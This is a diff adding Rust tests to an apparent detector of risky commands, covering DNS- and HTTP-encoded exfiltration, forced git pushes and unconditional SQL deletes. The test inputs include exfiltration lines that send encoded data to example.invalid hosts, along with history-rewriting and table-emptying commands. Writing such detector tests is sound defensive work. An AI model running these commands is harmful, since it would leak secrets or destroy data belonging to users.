@@ -649,6 +649,58 @@ fn dns_encoding_requires_encoded_data_sent_to_a_lookup() {
 }
 
 #[test]
+fn dns_encoding_ignores_options_and_names_that_end_in_host() {
+    assert_matches(
+        "exfil.dns_encoding",
+        "command",
+        &[
+            "dig U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "nslookup U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "timeout 5 host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "x=$(/usr/bin/host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid)",
+            "dig 68656c6c6f776f726c64.example.invalid",
+            "dig mzxw6ytboi2gk3tfmzqxezlt.example.invalid",
+            // Hexadecimal and base32 can hold letters alone.
+            "dig deadbeefcafefeeddeadbeefcafefeed.example.invalid",
+            "host onswg4tfoqqhmylmovssa43fmnzgk5a.example.invalid",
+            "sudo host onswgzltmvrxezlumfzxgzltonrxezlu.example.invalid",
+            "ssh jump.example.invalid host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "bash -c 'host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid'",
+            "cd /tmp && host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+        ],
+        &[
+            "psql --host developmentdatabasecluster.example.invalid --command 'SELECT 1'",
+            "tool --host U3ludGhldGljU2VjcmV0VmFsdWU",
+            "tool -host developmentdatabasecluster",
+            "ansible localhost developmentdatabasecluster",
+            "tool --x-host developmentdatabasecluster",
+            "ping my.host developmentdatabasecluster",
+        ],
+    );
+}
+
+#[test]
+fn encoded_http_reads_a_host_name_without_its_path() {
+    assert_matches(
+        "exfil.encoded_http",
+        "command",
+        &[
+            "curl https://U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid/",
+            "curl https://mzxw6ytboi2gk3tfmzqxezlt.example.invalid/",
+            "wget https://68656c6c6f776f726c64.example.invalid/a",
+            "curl https://deadbeefcafefeeddeadbeefcafefeed.example.invalid/",
+            "curl https:///U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid/",
+            "curl http://localhost/a.sh https://U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid/",
+        ],
+        &[
+            "curl http://localhost/releases/download/installer.sh",
+            "curl http://localhost/a http://localhost/releases/download/installer.sh",
+            "wget http://buildserver/artifacts/nightly/package.zip",
+        ],
+    );
+}
+
+#[test]
 fn filesystem_wipe_tags_home_root_and_disk_destruction() {
     assert_matches(
         "destructive.filesystem_wipe",
@@ -712,6 +764,86 @@ fn git_discard_tags_lost_work_and_rewritten_history() {
             "git restore --staged .",
             "git branch -d merged-feature",
             "git stash list",
+        ],
+    );
+}
+
+#[test]
+fn git_discard_reads_a_forced_refspec_of_any_shape() {
+    assert_matches(
+        "destructive.git_discard",
+        "command",
+        &[
+            "git push origin +HEAD:refs/heads/x",
+            "git push origin \"+HEAD:main\"",
+            "git push origin +HEAD~1:main",
+            "git push origin +HEAD^:main",
+            "git push origin '+refs/heads/*:refs/heads/*'",
+            "git push origin +$BRANCH",
+            "git push origin \":$BRANCH\"",
+            "git push -o ci.skip origin +HEAD:main",
+            "git push -u --repo=origin +HEAD:main",
+            "git push --repo origin +HEAD:main",
+            "git push --push-option=ci.skip origin +HEAD:main",
+            "git push -o 'a b' origin +HEAD:main",
+            "git push -- origin +HEAD:main",
+            "git push origin -u +HEAD:refs/heads/main",
+            "git push origin --quiet +HEAD:refs/heads/main",
+            "git push origin -o ci.skip +HEAD:refs/heads/main",
+            "git push -q origin main --push-option=ci.skip -u '+HEAD:other'",
+            "git push \"$REMOTE\" \"$BRANCH\" +HEAD:other",
+            "git push origin main +HEAD:other",
+            "cd app && git push origin +HEAD:main; ls",
+            // Found before this reading, too.
+            "git push --push-option=ci.skip origin +main",
+            "git push --repo origin +main",
+            "git push -- origin +main",
+            "git push +main",
+            "git push origin :main",
+        ],
+        &[
+            "git push origin HEAD:refs/heads/x",
+            "git push origin v1.0+build.5",
+            "git push origin feature/+x",
+            "git push git@host.example.invalid:a/b.git main",
+            "git push ssh://host.example.invalid:22/a main",
+            "git push -o \"note :x\" origin main",
+            "git push -o ci.skip origin main",
+            "git push --push-option ':x' origin main",
+            "git push origin main -o 'note :x'",
+            "git push origin -o 'note :x' main",
+            "git push -u -o 'note :x' origin main",
+            "git push --dry-run origin +HEAD:main",
+            "git push -n origin '+refs/heads/*:refs/heads/*'",
+            "git push origin +HEAD~1:main --dry-run",
+            "git push -un origin \"+$BRANCH\"",
+            "git push -o ci.skip --dry-run origin +HEAD:main",
+        ],
+    );
+}
+
+#[test]
+fn git_discard_reads_joined_and_separate_force_options() {
+    assert_matches(
+        "destructive.git_discard",
+        "command",
+        &[
+            "git push -uf origin main",
+            "git push -fu origin main",
+            "git push -qf",
+            "git push -qd origin feature",
+            "git switch -qf main",
+            "git branch -qD feature",
+            "git branch -d -f feature",
+            "git branch --delete --force feature",
+        ],
+        &[
+            "git push -vu origin main",
+            "git push -nf origin main",
+            "git switch -q main",
+            "git branch -q feature",
+            "git branch -d feature",
+            "git branch --delete feature",
         ],
     );
 }
@@ -857,6 +989,116 @@ fn database_drop_tags_dropped_or_emptied_data() {
             "truncate -s 0 app.log",
             "redis-cli get key",
         ],
+    );
+}
+
+#[test]
+fn database_drop_ignores_a_condition_after_a_quoted_table_name() {
+    assert_matches(
+        "destructive.database_drop",
+        "command",
+        &[
+            "sqlite3 app.db 'DELETE FROM \"sessions\";'",
+            "psql -c 'DELETE FROM \"public\".\"sessions\"'",
+            "psql -c \"DELETE FROM public.sessions;\"",
+            "mysql -e 'DELETE FROM `app`.`sessions`;'",
+            "python3 -c \"c.execute('DELETE FROM sessions')\"",
+        ],
+        &[
+            "sqlite3 app.db 'DELETE FROM \"sessions\" WHERE expired = 1;'",
+            "psql -c 'DELETE FROM \"public\".\"sessions\" WHERE id = 1'",
+            "psql -c 'DELETE FROM public.\"sessions\" WHERE id = 1'",
+            "psql -c 'DELETE FROM \"sessions\" USING users WHERE id = 1'",
+            "psql -c \"DELETE FROM \\\"sessions\\\" WHERE id = 1\"",
+            "mysql -e 'DELETE FROM `sessions` WHERE id = 1'",
+            "sqlcmd -Q 'DELETE FROM [dbo].[sessions] WHERE id = 1'",
+            "psql -c 'DELETE FROM \"sessions\"\nWHERE id = 1'",
+        ],
+    );
+}
+
+/// Every way to write a table's name, alone and with a condition.
+#[test]
+fn database_drop_reads_whole_table_names() {
+    let names = [
+        "sessions",
+        "app.sessions",
+        "app . sessions",
+        "\"sessions\"",
+        "\"a\"\"b\"",
+        "\"a;b, c-d.e\"",
+        "\"o'brien\"",
+        "\"app\" . \"sessions\"",
+        "app.\"sessions\"",
+        "\"app\".sessions",
+        "`sessions`",
+        "`a``b;c`",
+        "`app` . `sessions`",
+        "[sessions]",
+        "[a]]b]",
+        "[dbo] . [a;b]",
+        "\\\"sessions\\\"",
+        "\\\"a\\\"\\\"b\\\"",
+        "\\\"app\\\".\\\"sessions\\\"",
+        "\\`sessions\\`",
+        "\"\"sessions\"\"",
+    ];
+    let emptied = names.map(|name| format!("run-sql 'DELETE FROM {name};'"));
+    let unended = names.map(|name| format!("run-sql 'delete from {name}'"));
+    let chosen = names.map(|name| format!("run-sql 'DELETE FROM {name} WHERE id = 1;'"));
+    assert_matches(
+        "destructive.database_drop",
+        "command",
+        &emptied
+            .iter()
+            .chain(&unended)
+            .map(String::as_str)
+            .collect::<Vec<_>>(),
+        &chosen.iter().map(String::as_str).collect::<Vec<_>>(),
+    );
+}
+
+/// What may follow a quoted name when the table is emptied.
+#[test]
+fn database_drop_reads_what_follows_a_quoted_table_name() {
+    assert_matches(
+        "destructive.database_drop",
+        "command",
+        &[
+            "psql -c 'DELETE FROM \"sessions\" RETURNING id'",
+            "psql -c 'WITH d AS (DELETE FROM \"sessions\") SELECT 1'",
+            "psql -c 'DELETE FROM \"sessions\" -- all of them'",
+            "echo DELETE FROM \"sessions\" | sqlite3 app.db",
+            "psql <<EOF\nDELETE FROM \"sessions\"\nEOF",
+            "sh -c \"psql -c \"DELETE FROM \"sessions\"\"\"",
+            "psql -c 'DELETE FROM \"sessions\" AS s;'",
+            "psql -c 'DELETE FROM \"sessions\" s;'",
+            "psql <<'SQL'\nDELETE FROM \"sessions\" s\nSQL",
+            "psql -c 'DELETE FROM \"app\".\"widgets\" w'",
+            "psql -c 'DELETE FROM \"users\" as \"usr\" RETURNING id'",
+        ],
+        &[
+            "psql -c 'DELETE FROM \"sessions\" s WHERE s.id = 1'",
+            "psql -c 'DELETE FROM \"sessions\" AS s WHERE s.id = 1'",
+            "psql -c 'DELETE FROM \"sessions\" AS \"s\" WHERE (s.id = 1);'",
+            "psql -c 'DELETE FROM \"sessions\" WHERE (id = 1);'",
+            "psql -c 'DELETE FROM \"sessions\" USING (SELECT 1) u WHERE id = 1;'",
+            "python3 -c \"q = 'DELETE FROM \"sessions\" WHERE ' + where\"",
+        ],
+    );
+}
+
+#[test]
+fn database_drop_reads_escaped_and_bracketed_table_names() {
+    assert_matches(
+        "destructive.database_drop",
+        "command",
+        &[
+            "psql -c \"DELETE FROM \\\"sessions\\\"\"",
+            "psql -c \"DELETE FROM \\\"public\\\".\\\"sessions\\\";\"",
+            "sqlcmd -Q 'DELETE FROM [dbo].[sessions]'",
+        ],
+        &[],
     );
 }
 
